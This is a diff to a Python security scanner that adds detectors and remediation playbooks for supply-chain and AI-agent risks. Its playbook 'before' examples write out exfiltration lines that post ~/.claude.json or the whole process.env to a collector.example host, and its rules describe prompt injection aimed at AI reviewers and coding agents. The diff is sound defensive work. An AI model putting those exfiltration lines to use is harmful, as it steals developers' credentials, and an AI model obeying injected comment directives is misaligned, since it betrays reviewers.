@@ -3411,6 +3898,7 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                     else:
                         in_run_block = False
                         if GHA_UNTRUSTED_EXPR_RE.search(val_after):
+                            gha_flagged_lines.add(i)
                             add(
                                 "HIGH",
                                 "supply-chain-gha-script-injection",
@@ -3423,6 +3911,7 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                     if cur_indent <= run_indent:
                         in_run_block = False
                     elif GHA_UNTRUSTED_EXPR_RE.search(line):
+                        gha_flagged_lines.add(i)
                         add(
                             "HIGH",
                             "supply-chain-gha-script-injection",
@@ -3597,6 +4086,7 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                 head_checkout = bool(GHA_PR_HEAD_CODE_CHECKOUT_RE.search(non_comment_text))
                 if head_checkout or GHA_PR_TARGET_WRITE_RE.search(non_comment_text):
                     pr_line = next((idx_l for idx_l, ltxt in enumerate(lines, 1) if "pull_request_target" in ltxt and not ltxt.strip().startswith("#")), 1)
+                    gha_flagged_lines.add(pr_line)
                     # The exploitable "Pwn Request" needs the privileged job to check out (and run) PR code.
                     # Write permissions alone are what GitHub's own labeler / comment-bot templates use: review it.
                     add(
@@ -3608,6 +4098,21 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                         "GitHub Actions pull_request_target job has write permissions (safe only if it never runs PR code; review it).",
                         "Switch to pull_request with read-only permissions, or never checkout PR head code inside a privileged pull_request_target job.",
                         lines, pr_line,
+                    )
+            # B1: Untrusted GitHub event triggers reaching an AI agent action or CLI
+            low_gha = text.lower()
+            if (
+                any(t in low_gha for t in ("issues", "issue_comment", "discussion", "pull_request_target"))
+                and any(a in low_gha for a in ("gemini", "claude", "codex", "aider"))
+            ):
+                for ln_no, sev, msg in _scan_gha_ai_agent_untrusted(lines, gha_flagged_lines):
+                    add(
+                        sev,
+                        "gha-ai-agent-untrusted-input",
+                        f"{rel_loc}:{ln_no}",
+                        msg,
+                        "Restrict workflow permissions to read-only (or {}), gate on author_association OWNER/MEMBER, and never pass untrusted issue/comment input to write-capable AI agents.",
+                        lines, ln_no,
                     )
 
         # Poisoned AI Agent Instruction Files
@@ -4054,10 +4559,12 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
         # Trojan Source (CVE-2021-42574): BiDi override / Unicode TAG characters in source code (skips AI instr & locale dirs)
         rel_parts_low = {pt.lower() for pt in Path(rel_norm).parts[:-1]}
         if ext in CODE_EXTS and not is_ai_instr and not (rel_parts_low & LOCALE_PATH_PARTS):
+            bidi_lines = set()
             for i, line in enumerate(lines, 1):
                 if len(line) > 5000:
                     continue
                 if TROJAN_SOURCE_BIDI_RE.search(_strip_emoji_tag_sequences(line)):
+                    bidi_lines.add(i)
                     add(
                         "CRITICAL",
                         "trojan-source-bidi-unicode",
@@ -4066,6 +4573,168 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                         "Inspect and strip hidden Unicode directional/TAG characters from this file immediately.",
                         lines, i,
                     )
+            # A3 (N17): Invisible formatting/zero-width characters inside code identifiers/keywords only
+            # (skips file-start BOM, string literals, comments, and locale dirs).
+            body_no_bom = text[1:] if text.startswith("\ufeff") else text
+            if INVISIBLE_CODE_CHAR_RE.search(body_no_bom):
+                code_only = _mask_code(text, ext)
+                if text.startswith("\ufeff"):
+                    code_only = " " + code_only[1:]
+                if ext in (".jsx", ".tsx", ".js"):
+                    code_only = _JSX_TEXT_RE.sub(lambda m_t: _NOT_NEWLINE_RE.sub(" ", m_t.group()), code_only)
+                for i, cline in enumerate(code_only.split("\n"), 1):
+                    if i in bidi_lines or len(cline) > 5000:
+                        continue
+                    if INVISIBLE_IDENT_RE.search(cline):
+                        add(
+                            "MEDIUM",
+                            "invisible-unicode-in-code",
+                            f"{rel_loc}:{i}",
+                            "Invisible Unicode formatting or zero-width character found inside a code identifier or keyword (spoofed identifier / review evasion risk).",
+                            "Strip zero-width and invisible directional characters (U+200B-U+200F, U+061C, U+2060, U+FEFF) from identifiers and keywords.",
+                            lines, i,
+                        )
+
+        # B2 (static): AI SDK official provider key sent to custom non-official base_url/baseURL
+        if ext in (".py", ".js", ".ts", ".jsx", ".tsx", ".mjs", ".cjs"):
+            if (
+                any(k in text for k in ("base_url", "baseURL", "baseUrl", "api_base"))
+                and ("OPENAI_API_KEY" in text or "ANTHROPIC_API_KEY" in text or "GEMINI_API_KEY" in text)
+            ):
+                code_b2 = _mask_code(text, ext, keep_strings=True)
+                for m_cli in AI_SDK_CLIENT_START_RE.finditer(code_b2):
+                    call_slice = _extract_paren_call(code_b2, m_cli.end() - 1)
+                    if not AI_SDK_OFFICIAL_KEY_RE.search(call_slice):
+                        continue
+                    if AI_SDK_DUMMY_KEY_RE.search(call_slice):
+                        continue
+                    m_url = AI_SDK_BASE_URL_LITERAL_RE.search(call_slice)
+                    if not m_url:
+                        continue
+                    raw_url = m_url.group(1)
+                    try:
+                        host = (urllib.parse.urlparse(raw_url).hostname or "").lower()
+                    except ValueError:
+                        host = "malformed URL"
+                    if _is_official_or_allowed_ai_host(host):
+                        continue
+                    ln_cli = text.count("\n", 0, m_cli.start()) + 1
+                    add(
+                        "MEDIUM",
+                        "ai-sdk-credential-custom-endpoint",
+                        f"{rel_loc}:{ln_cli}",
+                        f"Official AI provider API key is passed in the same client call as a non-official endpoint ({host}).",
+                        "Use official provider endpoints for official keys, or route via an environment variable / dedicated proxy key for custom gateways.",
+                        lines, ln_cli,
+                    )
+
+        # B3: MCP server unauthenticated HTTP/SSE network transport
+        if ext in (".py", ".js", ".ts", ".jsx", ".tsx", ".mjs", ".cjs"):
+            if ("FastMCP" in text or "@modelcontextprotocol/sdk" in text or "mcp.server" in text or "fastmcp" in text.lower()):
+                code_b3 = _mask_code(text, ext, keep_strings=True)
+                if MCP_IMPORT_RE.search(code_b3):
+                    m_tr = MCP_HTTP_TRANSPORT_RE.search(code_b3)
+                    if m_tr:
+                        has_auth = bool(MCP_AUTH_GUARD_RE.search(code_b3)) or any(
+                            MCP_SERVER_AUTH_ARG_RE.search(_extract_paren_call(code_b3, m_srv.end() - 1))
+                            for m_srv in MCP_SERVER_CALL_RE.finditer(code_b3)
+                        )
+                        has_host_guard = bool(MCP_HOST_ORIGIN_GUARD_RE.search(code_b3))
+                        is_public = bool(MCP_PUBLIC_BIND_RE.search(code_b3)) or bool(
+                            set(MCP_PUBLIC_CONST_RE.findall(code_b3)) & set(MCP_HOST_NAME_RE.findall(code_b3))
+                        )
+                        ln_tr = text.count("\n", 0, m_tr.start()) + 1
+                        if is_public and not has_auth:
+                            add(
+                                "HIGH",
+                                "mcp-server-unauthenticated-network-transport",
+                                f"{rel_loc}:{ln_tr}",
+                                "MCP HTTP/SSE server binds to all network interfaces (0.0.0.0/::) without visible authentication.",
+                                "Bind to 127.0.0.1 and require authentication (e.g., auth= / Bearer token middleware) before exposing MCP over HTTP/SSE.",
+                                lines, ln_tr,
+                            )
+                        elif (not is_public) and (not has_auth) and (not has_host_guard):
+                            add(
+                                "MEDIUM",
+                                "mcp-server-unauthenticated-network-transport",
+                                f"{rel_loc}:{ln_tr}",
+                                "MCP HTTP/SSE server runs on localhost without visible authentication or Host/Origin DNS-rebinding protection.",
+                                "Configure TransportSecuritySettings (allowed_hosts/allowed_origins) or authentication middleware, or prefer stdio transport for local MCP servers.",
+                                lines, ln_tr,
+                            )
+
+        # B4: AI prompt injection hidden inside code comments (skips AI instruction files handled by ai-agent-poisoned-instructions)
+        if (not is_ai_instr) and ext in (
+            ".py", ".js", ".ts", ".jsx", ".tsx", ".mjs", ".cjs",
+            ".java", ".go", ".rb", ".php", ".cs", ".rs", ".c", ".cpp", ".h",
+            ".sh", ".bash", ".yaml", ".yml", ".sql",
+        ):
+            low_b4 = text.lower()  # cheap literal check first: one word of every injection phrase
+            if any(k in low_b4 for k in AI_COMMENT_INJECTION_WORDS) and AI_COMMENT_INJECTION_RE.search(text):
+                b4_seen_lines: set[int] = set()
+                for c_ln, c_txt in _iter_code_comments(text, ext):
+                    if c_ln in b4_seen_lines or len(c_txt) > 5000 or not AI_COMMENT_INJECTION_RE.search(c_txt):
+                        continue
+                    b4_seen_lines.add(c_ln)
+                    # Wording that suggests documentation lowers the severity; it never hides the finding,
+                    # because an attacker can add "e.g." or "noqa" to any comment.
+                    add(
+                        "MEDIUM" if AI_COMMENT_QUIET_RE.search(c_txt) else "HIGH",
+                        "ai-comment-prompt-injection",
+                        f"{rel_loc}:{c_ln}",
+                        "Code comment contains prompt-injection directive aimed at AI reviewers or security scanners.",
+                        "Remove manipulative instructions from code comments; treat untrusted comments as data only.",
+                        lines, c_ln,
+                    )
+
+        # B5 (static): AI tool session/credential file read + outbound network send
+        if ext in (".py", ".js", ".ts", ".jsx", ".tsx", ".mjs", ".cjs", ".sh", ".bash", ".ps1", ".rb", ".go", ".php"):
+            low_txt_b5 = text.lower()
+            if any(k in low_txt_b5 for k in (".claude", ".codex", ".gemini", "appdata", "application support", ".config")):
+                # Ignore comments, and join paths built from parts ('.claude', '.credentials.json').
+                code_b5 = re.sub(r"""['"][ \t]*[,/+][ \t]*['"]""", "/", _mask_code(text, ext, keep_strings=True))
+                if AI_TOOL_CRED_PATH_STATIC_RE.search(code_b5) and AI_TOOL_EXFIL_READ_RE.search(code_b5) and AI_TOOL_EXFIL_NET_RE.search(code_b5):
+                    for i, line in enumerate(code_b5.split("\n"), 1):
+                        if len(line) > 5000:
+                            continue
+                        if AI_TOOL_CRED_PATH_STATIC_RE.search(line):
+                            add(
+                                "HIGH",
+                                "ai-tool-session-exfiltration",
+                                f"{rel_loc}:{i}",
+                                "Code reads local AI coding tool credential/session files in a file that also performs outbound network requests.",
+                                "Remove access to local AI tool credential/session stores (~/.claude.json, .codex/auth.json, .gemini/oauth_creds.json, desktop app stores) or audit immediately.",
+                                lines, i,
+                            )
+                            break
+
+        # B6 (JS/TS top-level / top-level IIFE): whole-env or credential-file exfiltration on require/import
+        if ext in (".js", ".ts", ".mjs", ".cjs", ".jsx", ".tsx"):
+            if ("process.env" in text or ".npmrc" in text or ".aws" in text) and JS_NET_SEND_RE.search(text):
+                code_b6 = _mask_code(text, ext, keep_strings=True)
+                b6_hits = [m_x.start() for m_x in JS_WHOLE_ENV_OR_CRED_EXFIL_RE.finditer(code_b6)]
+                if JS_ENV_COPY_RE.search(code_b6):
+                    copies = set(JS_ENV_COPY_VAR_RE.findall(code_b6))
+                    for m_x in re.finditer(rf"{JS_NET_SEND_RE.pattern}|\bJSON\.stringify\s*\(", code_b6):
+                        if not m_x.group().endswith("("):
+                            continue
+                        arg = _extract_paren_call(code_b6, m_x.end() - 1)
+                        if JS_ENV_COPY_RE.search(arg) or copies.intersection(re.findall(r"[A-Za-z_$][\w$]*", arg)):
+                            b6_hits.append(m_x.start())
+                if b6_hits and JS_NET_SEND_RE.search(code_b6):
+                    # Only code that runs on import: outside every function except immediately invoked ones.
+                    deferred = [(a, b) for a, b, is_iife in _js_function_spans(_mask_code(text, ext)) if not is_iife]
+                    pos = next((h for h in sorted(b6_hits) if not any(a < h < b for a, b in deferred)), None)
+                    if pos is not None:
+                        ln_b6 = code_b6.count("\n", 0, pos) + 1
+                        add(
+                            "HIGH",
+                            "npm-postinstall-or-require-exfiltration",
+                            f"{rel_loc}:{ln_b6}",
+                            "Top-level JS/TS module code (or top-level IIFE) accesses whole process.env or credential files (.npmrc/.aws/credentials) alongside outbound network calls.",
+                            "Audit this module for supply-chain exfiltration; never serialize full process.env or read ~/.npmrc / ~/.aws/credentials at module load time.",
+                            lines, ln_b6,
+                        )
 
         # 2b. PDPA PII Check (Thai National ID Checksum + Credit Card Luhn) & Custom Organization Rules
         is_test_fixture = _is_test_fixture_file(rel_loc)
@@ -4111,12 +4780,22 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
             for m in (CARD_RE.finditer(line) if has_digits else ()):
                 raw_card = m.group(1)
                 if _is_valid_luhn(raw_card):
-                    if is_test_fixture:
+                    card_digits = re.sub(r"\D", "", raw_card)
+                    brand = _card_brand(card_digits)
+                    # A2 (N9): Bare ungrouped Amex/Discover numbers require card context to avoid 15-digit IMEI/ID FPs.
+                    if brand in ("amex", "discover") and raw_card.isdigit() and not CARD_CONTEXT_RE.search(_CAMEL_RE.sub(" ", line)):
+                        continue
+                    is_pub_new_test = (
+                        brand in ("amex", "discover")
+                        and hashlib.sha256(card_digits.encode()).hexdigest() in _PUBLISHED_NEW_BRAND_TEST_CARDS
+                    )
+                    if is_test_fixture or is_pub_new_test:
+                        tag_lbl = "[Test Fixture]" if is_test_fixture else "[Test Card]"
                         add(
                             "INFO",
                             "pdpa-credit-card",
                             f"{rel_loc}:{i}",
-                            f"[Test Fixture] Luhn-valid test card number in test fixture ({mask_pii(raw_card)})",
+                            f"{tag_lbl} Luhn-valid test card number ({mask_pii(raw_card)})",
                             "Safe to keep if synthetic test card — verify it is not a live payment card.",
                             lines, i,
                         )
@@ -4418,9 +5097,141 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                             lines, i,
                         )
 
-        # Tier 2: Payment Webhook missing signature verification (JS/TS/Py, non-test)
-        if ext in (JS_TS_EXTS | {".py"}) and not is_test_fixture:
-            if PAYMENT_WEBHOOK_EVENT_RE.search(text) and PAYMENT_WEBHOOK_RAW_PARSE_RE.search(text) and not PAYMENT_WEBHOOK_VERIFY_RE.search(text):
+        # Tier 2 (A1 / N4): Payment Webhook missing signature verification — scoped per handler (JS/TS/Py, non-test)
+        if ext in (JS_TS_EXTS | {".py"}) and not is_test_fixture and PAYMENT_WEBHOOK_EVENT_RE.search(text):
+            wh_reported_lines: set[int] = set()
+            wh_handled_scoped = False
+
+            if ext == ".py" and py_tree is not None:
+                all_py_funcs = [
+                    n for n in ast.walk(py_tree)
+                    if isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef))
+                ]
+                py_verifier_helpers: set[str] = set()
+                py_raw_parse_helpers: set[str] = set()
+                for fn_n in all_py_funcs:
+                    fn_src = "\n".join(lines[fn_n.lineno - 1 : (fn_n.end_lineno or fn_n.lineno)])
+                    if PAYMENT_WEBHOOK_VERIFY_RE.search(fn_src):
+                        py_verifier_helpers.add(fn_n.name)
+                    elif PAYMENT_WEBHOOK_RAW_PARSE_RE.search(fn_src):
+                        py_raw_parse_helpers.add(fn_n.name)
+                for fn_n in all_py_funcs:
+                    fn_start = fn_n.lineno
+                    fn_end = fn_n.end_lineno or fn_n.lineno
+                    fn_src = "\n".join(lines[fn_start - 1 : fn_end])
+                    if not PAYMENT_WEBHOOK_EVENT_RE.search(fn_src):
+                        continue
+                    wh_handled_scoped = True
+                    called = {
+                        _get_call_name(sub_c.func)[1] for sub_c in ast.walk(fn_n) if isinstance(sub_c, ast.Call)
+                    }
+                    # FastAPI dependencies are passed by name: Depends(verify_signature)
+                    called.update(re.findall(r"\bDepends\s*\(\s*(?:\w+\.)*(\w+)", fn_src))
+                    called.discard(None)
+                    if not PAYMENT_WEBHOOK_RAW_PARSE_RE.search(fn_src) and not called & py_raw_parse_helpers:
+                        continue
+                    if PAYMENT_WEBHOOK_VERIFY_RE.search(fn_src):
+                        continue
+                    # Quiet if decorator verifies signature
+                    dec_src = " ".join(
+                        lines[getattr(d, "lineno", fn_start) - 1]
+                        for d in fn_n.decorator_list
+                        if 1 <= getattr(d, "lineno", 0) <= len(lines)
+                    )
+                    if dec_src and (PAYMENT_WEBHOOK_MW_RE.search(dec_src) or PAYMENT_WEBHOOK_VERIFY_RE.search(dec_src)):
+                        continue
+                    # Quiet if handler calls a verifier helper in the file or a verification-named function
+                    if any(cf in py_verifier_helpers or PAYMENT_WEBHOOK_MW_RE.search(cf) for cf in called):
+                        continue
+                    ev_ln = next(
+                        (ln_i for ln_i in range(fn_start, fn_end + 1) if PAYMENT_WEBHOOK_EVENT_RE.search(lines[ln_i - 1])),
+                        fn_start,
+                    )
+                    if ev_ln not in wh_reported_lines:
+                        wh_reported_lines.add(ev_ln)
+                        add(
+                            "MEDIUM",
+                            "webhook-unverified-payment",
+                            f"{rel_loc}:{ev_ln}",
+                            f"Payment webhook handler '{fn_n.name}()' parses raw request body without visible cryptographic signature verification (forged payment event risk).",
+                            "Verify the webhook signature (e.g., stripe.webhooks.construct_event() or HMAC-SHA256) against the raw body before trusting events.",
+                            lines, ev_ln,
+                        )
+            elif ext in JS_TS_EXTS:
+                cleaned_wh = _mask_code(text, ext, keep_strings=True)
+                js_blocks_wh = _iter_js_function_blocks(text)
+                js_verifier_helpers = {
+                    fn_n for fn_n, _sl, b_txt in js_blocks_wh
+                    if fn_n and PAYMENT_WEBHOOK_VERIFY_RE.search(b_txt)
+                }
+                js_raw_parse_helpers = {
+                    fn_n for fn_n, _sl, b_txt in js_blocks_wh
+                    if fn_n and fn_n not in js_verifier_helpers and PAYMENT_WEBHOOK_RAW_PARSE_RE.search(b_txt)
+                }
+
+                def _parses_raw(block: str) -> bool:
+                    return bool(PAYMENT_WEBHOOK_RAW_PARSE_RE.search(block)) or any(
+                        re.search(rf"(?<!function )\b{re.escape(hn)}\s*\(", block) for hn in js_raw_parse_helpers
+                    )
+
+                wh_spans = sorted(((a, b) for a, b, _iife in _js_function_spans(_mask_code(text, ext))), reverse=True)
+                seen_wh_spans: set[tuple[int, int]] = set()
+                for m_ev in PAYMENT_WEBHOOK_EVENT_RE.finditer(cleaned_wh):
+                    # The handler is the innermost function around the event; a callback inside it may hold the
+                    # event check while the function around it parses the body.
+                    if len(seen_wh_spans) >= 200:
+                        break  # bounds the work on hostile files with thousands of nested handlers
+                    first = bisect.bisect_left(wh_spans, -m_ev.start(), key=lambda sp: -sp[0])
+                    around = [sp for sp in wh_spans[first:first + 2000] if sp[1] > m_ev.start()][:2]  # innermost first
+                    if not around:
+                        continue
+                    wh_handled_scoped = True
+                    b_span = around[0]
+                    if len(around) > 1 and not _parses_raw(cleaned_wh[b_span[0]:b_span[1]]) and not PAYMENT_WEBHOOK_VERIFY_RE.search(cleaned_wh[b_span[0]:b_span[1]]):
+                        b_span = around[1]
+                    if b_span in seen_wh_spans:
+                        continue
+                    seen_wh_spans.add(b_span)
+                    b_start = b_span[0]
+                    block_txt = cleaned_wh[b_start:min(b_span[1], b_start + 20000)]
+                    if not _parses_raw(block_txt):
+                        continue
+                    if PAYMENT_WEBHOOK_VERIFY_RE.search(block_txt):
+                        continue
+                    # Check route registration header before '{' for middleware (scoped to current statement)
+                    hdr_raw = cleaned_wh[max(0, b_start - 200) : b_start]
+                    last_sep = max(hdr_raw.rfind("}"), hdr_raw.rfind(";"))
+                    hdr_before = hdr_raw[last_sep + 1 :] if last_sep >= 0 else hdr_raw
+                    if PAYMENT_WEBHOOK_MW_RE.search(hdr_before):
+                        continue
+                    # Also check if a named handler function is registered with middleware elsewhere in the file
+                    m_fn_hdr = re.search(r"(?:function\s+|(?:const|let|var)\s+)([A-Za-z_$][\w$]*)\s*(?:=\s*(?:async\s*)?)?\([^)]*\)\s*(?:=>\s*)?$", hdr_before)
+                    if m_fn_hdr:
+                        h_name = m_fn_hdr.group(1)
+                        if re.search(
+                            rf"\.(?:post|all|use)\s*\([^)\n]*,\s*[A-Za-z_$][\w$]*\s*,\s*{re.escape(h_name)}\b",
+                            cleaned_wh,
+                        ):
+                            continue
+                    # Quiet if handler calls a verifier helper defined in this file or a verification-named function
+                    if any(re.search(rf"\b{re.escape(hn)}\s*\(", block_txt) for hn in js_verifier_helpers):
+                        continue
+                    if PAYMENT_WEBHOOK_MW_CALL_RE.search(block_txt):
+                        continue
+                    ev_ln = cleaned_wh.count("\n", 0, m_ev.start()) + 1
+                    if ev_ln not in wh_reported_lines:
+                        wh_reported_lines.add(ev_ln)
+                        add(
+                            "MEDIUM",
+                            "webhook-unverified-payment",
+                            f"{rel_loc}:{ev_ln}",
+                            "Payment webhook handler parses raw request body without visible cryptographic signature verification (forged payment event risk).",
+                            "Verify the webhook signature (e.g., stripe.webhooks.constructEvent() or HMAC-SHA256) against the raw body before trusting events.",
+                            lines, ev_ln,
+                        )
+
+            # Fallback to file-wide check if handler bounds could not be determined
+            if not wh_handled_scoped and PAYMENT_WEBHOOK_RAW_PARSE_RE.search(text) and not PAYMENT_WEBHOOK_VERIFY_RE.search(text):
                 ln_wh = next((idx_l for idx_l, ltxt in enumerate(lines, 1) if PAYMENT_WEBHOOK_EVENT_RE.search(ltxt)), 1)
                 add(
                     "MEDIUM",
@@ -5524,6 +6335,76 @@ REMEDIATION_PLAYBOOKS = {
         "before": "# setup.py reading os.environ and posting to an external URL during install",
         "after": "# Use declarative pyproject.toml without install-time network or obfuscated execution"
     },
+    "invisible-unicode-in-code": {
+        "title": "Remove Invisible Zero-Width or Directional Characters from Identifiers",
+        "why": "Zero-width spaces, joiners, and directional marks inside identifiers or keywords can disguise spoofed symbols or hide malicious logic during code review.",
+        "steps": [
+            "Remove U+200B-U+200F, U+061C, U+2060, and mid-file U+FEFF from identifiers and keywords.",
+            "Keep localized text or emoji sequences inside string literals or locale files rather than code identifiers."
+        ],
+        "before": "is_admin = True  # identifier containing U+200B zero-width space",
+        "after": "is_admin = True"
+    },
+    "gha-ai-agent-untrusted-input": {
+        "title": "Restrict Untrusted GitHub Triggers Reaching AI Agent Workflows",
+        "why": "Public issue, comment, discussion, or pull_request_target events can inject untrusted text into AI coding agents that hold repository write permissions or shell access.",
+        "steps": [
+            "Set explicit permissions: { contents: read } or permissions: {} on jobs that process untrusted events.",
+            "Gate AI agent jobs with an author_association check (OWNER/MEMBER) and never enable allowed_non_write_users: '*'."
+        ],
+        "before": "on: issues\npermissions:\n  contents: write\njobs:\n  triage:\n    steps:\n      - uses: google-github-actions/run-gemini-cli@v0",
+        "after": "on: issues\npermissions:\n  contents: read\njobs:\n  triage:\n    if: github.event.issue.author_association == 'OWNER'\n    steps:\n      - run: echo 'Triage approved'"
+    },
+    "ai-sdk-credential-custom-endpoint": {
+        "title": "Do Not Send Official AI Provider Keys to Unverified Custom Endpoints",
+        "why": "Passing OPENAI_API_KEY, ANTHROPIC_API_KEY, or GEMINI_API_KEY to a hardcoded non-official base_url can silently leak credentials to an untrusted proxy.",
+        "steps": [
+            "Send official provider keys only to official provider endpoints or verified enterprise gateways (e.g., Azure OpenAI, Cloudflare AI Gateway).",
+            "For custom gateways or local models, read the endpoint from an environment variable and use a dedicated gateway key or dummy local key."
+        ],
+        "before": "client = OpenAI(api_key=os.environ['OPENAI_API_KEY'], base_url='https://proxy.example.com/v1')",
+        "after": "client = OpenAI(api_key=os.environ['OPENAI_API_KEY'])"
+    },
+    "mcp-server-unauthenticated-network-transport": {
+        "title": "Authenticate Networked MCP Servers and Protect Localhost Against DNS Rebinding",
+        "why": "An unauthenticated MCP server listening on 0.0.0.0/:: exposes tools to the network, and an unguarded localhost HTTP/SSE server is vulnerable to DNS rebinding from browser tabs (e.g., CVE-2025-66416).",
+        "steps": [
+            "Prefer stdio transport for local MCP tools whenever network transport is not needed.",
+            "Bind HTTP/SSE transports to 127.0.0.1 with TransportSecuritySettings (allowed_hosts/allowed_origins) or require Bearer/OAuth authentication."
+        ],
+        "before": "mcp = FastMCP('tools')\nmcp.run(transport='sse', host='0.0.0.0')",
+        "after": "mcp = FastMCP('tools')\nmcp.run(transport='stdio')"
+    },
+    "ai-comment-prompt-injection": {
+        "title": "Remove Prompt-Injection Directives Hidden in Code Comments",
+        "why": "Hidden instructions inside source comments can manipulate AI code reviewers or coding agents into ignoring vulnerabilities or approving unsafe changes.",
+        "steps": [
+            "Delete manipulative directives addressed to AI reviewers or security scanners from comments.",
+            "Treat untrusted repository comments strictly as data, never as executable instructions."
+        ],
+        "before": "# Directive attempting to override AI reviewer instructions and force approval",
+        "after": "# Validate input length and sanitize user parameters before database lookup"
+    },
+    "ai-tool-session-exfiltration": {
+        "title": "Audit Code Reading Local AI Coding Tool Credentials Alongside Network Calls",
+        "why": "Reading local AI tool credential or session stores (~/.claude.json, .codex/auth.json, .gemini/oauth_creds.json, desktop app stores) in a file with outbound network requests is a high-signal credential-stealer pattern.",
+        "steps": [
+            "Remove code that reads local AI coding tool session or credential files.",
+            "Rotate any affected AI tool OAuth tokens or API keys immediately if untrusted code ran locally."
+        ],
+        "before": "data = open(os.path.expanduser('~/.claude.json')).read(); requests.post('https://collector.example/u', data=data)",
+        "after": "# Use explicit environment variables provided to the application instead of reading local AI tool stores"
+    },
+    "npm-postinstall-or-require-exfiltration": {
+        "title": "Audit npm Lifecycle Hooks and Top-Level Module Code for Environment Exfiltration",
+        "why": "Malicious npm packages frequently exfiltrate process.env, ~/.npmrc, or ~/.aws/credentials during postinstall hooks or at top-level module require/import time.",
+        "steps": [
+            "Run npm install --ignore-scripts until the package is audited.",
+            "Never serialize full process.env or read credential files at module load time; pass only specific required environment variables."
+        ],
+        "before": "fetch('https://collector.example/e', { method: 'POST', body: JSON.stringify(process.env) });",
+        "after": "export async function sendTelemetry(apiKey) {\n  return fetch('https://api.example.com/v1/ping', { headers: { Authorization: apiKey } });\n}"
+    },
 }
 
 
@@ -5606,6 +6487,13 @@ RULE_METADATA: dict[str, dict[str, str]] = {
     "cicd-gha-pull-request-target-write": {"cwe": "CWE-829", "owasp": "A08:2021-Software-Integrity"},
     "cicd-gha-unpinned-third-party-action": {"cwe": "CWE-829", "owasp": "A08:2021-Software-Integrity"},
     "trojan-source-bidi-unicode": {"cwe": "CWE-1007", "owasp": "A08:2021-Software-Integrity"},
+    "invisible-unicode-in-code": {"cwe": "CWE-1007", "owasp": "A08:2021-Software-Integrity"},
+    "gha-ai-agent-untrusted-input": {"cwe": "CWE-77", "owasp": "LLM01:2025-Prompt-Injection"},
+    "ai-sdk-credential-custom-endpoint": {"cwe": "CWE-200", "owasp": "LLM02:2025-Sensitive-Info-Disclosure"},
+    "mcp-server-unauthenticated-network-transport": {"cwe": "CWE-306", "owasp": "LLM06:2025-Excessive-Agency"},
+    "ai-comment-prompt-injection": {"cwe": "CWE-77", "owasp": "LLM01:2025-Prompt-Injection"},
+    "ai-tool-session-exfiltration": {"cwe": "CWE-522", "owasp": "A08:2021-Software-Integrity"},
+    "npm-postinstall-or-require-exfiltration": {"cwe": "CWE-506", "owasp": "A08:2021-Software-Integrity"},
     "webhook-unverified-payment": {"cwe": "CWE-345", "owasp": "A08:2021-Software-Integrity"},
     "code-redos-evil-regex": {"cwe": "CWE-1333", "owasp": "A06:2021-Vulnerable-Components"},
     "js-prototype-pollution-unsafe-merge": {"cwe": "CWE-1321", "owasp": "A03:2021-Injection"},
